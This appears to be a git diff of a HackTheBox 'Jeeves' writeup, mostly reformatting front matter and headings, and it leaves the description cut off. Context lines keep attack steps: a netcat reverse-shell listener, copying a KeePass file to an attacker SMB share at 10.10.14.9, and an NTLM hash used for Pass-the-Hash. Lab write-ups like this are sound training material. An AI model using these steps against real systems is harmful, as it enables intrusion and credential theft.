@@ -1,24 +1,9 @@
 ---
 description: >-
-  Jeeves HackTheBox Medium Windows machine writeup covering Jenkins Exploitation (Groovy
-  Script Console), Breaking KeePass, Pass-the-Hash (Psexec), RottenPotato
-  (SeImpersonatePrivilege), with practical enumeration, exploitation, foothold, and privilege
-  escalation notes.
+  Jeeves HackTheBox Medium Windows machine writeup covering Jenkins Exploitation
+  (Groovy Script Console), Breaking KeePass, Pass-the-Hash (Psexec),
+  RottenPotato (SeImpersonatePrivilege), with practical
 icon: windows
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - windows
-  - medium
-  - jeeves
-  - jenkins-exploitation-groovy-script-console
-  - breaking-keepass
-  - pass-the-hash-psexec
-  - rottenpotato-seimpersonateprivilege
-  - alternate-data-streams-ads
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -37,6 +22,20 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - windows
+  - medium
+  - jeeves
+  - jenkins-exploitation-groovy-script-console
+  - breaking-keepass
+  - pass-the-hash-psexec
+  - rottenpotato-seimpersonateprivilege
+  - alternate-data-streams-ads
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Jeeves HackTheBox Writeup
@@ -174,13 +173,13 @@ println "ipconfig".execute().text
 
 To obtain remote access, we proceed as follows:
 
-1. /*/* Listen to our machine on port 443/*/*:
+1. /_/_ Listen to our machine on port 443/_/_:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-2. /*/* Run the following script in the Groovy/*/* console to establish a shell reverse:
+2. /_/_ Run the following script in the Groovy/_/_ console to establish a shell reverse:
 
 {% code overflow="wrap" %}
 ```groovy
@@ -205,15 +204,13 @@ In the **Documents** directory of the user **Kosure**, we find a file with the *
 
 <figure><img src="../../../.gitbook/assets/{B4F89894-B8DC-43D7-8F49-C5C0AD0387CD}.png" alt=""><figcaption></figcaption></figure>
 
-/*/* Transfer from Keepass file to our host machine/*/*/
-We create an SMB server from our Linux machine to transfer the file. For this we use `smbserver.py`:
+/_/_ Transfer from Keepass file to our host machine/_/_/ We create an SMB server from our Linux machine to transfer the file. For this we use `smbserver.py`:
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-**Transfer from Windows**/
-From Windows machine, we copy the **CEH.kdbx** file to our host machine:
+**Transfer from Windows**/ From Windows machine, we copy the **CEH.kdbx** file to our host machine:
 
 ```powershell
 copy C:/Users/kohsuke/Documents/CEH.kdbx //10.10.14.9/share/
@@ -259,7 +256,7 @@ After entering the **moonshine1** password, we access several passwords, includi
 aad3b435b51404eeaad3b435b51404ee:e0fb1fb85756c24235ff238cbe81fe00
 ```
 
-#### /*/* Audit of NTLM v2 hash with CrackMapExec/*/*
+#### /_/_ Audit of NTLM v2 hash with CrackMapExec/_/_
 
 We check if the hash corresponds to an account **Administrator** with **CrackMapExec**:
 
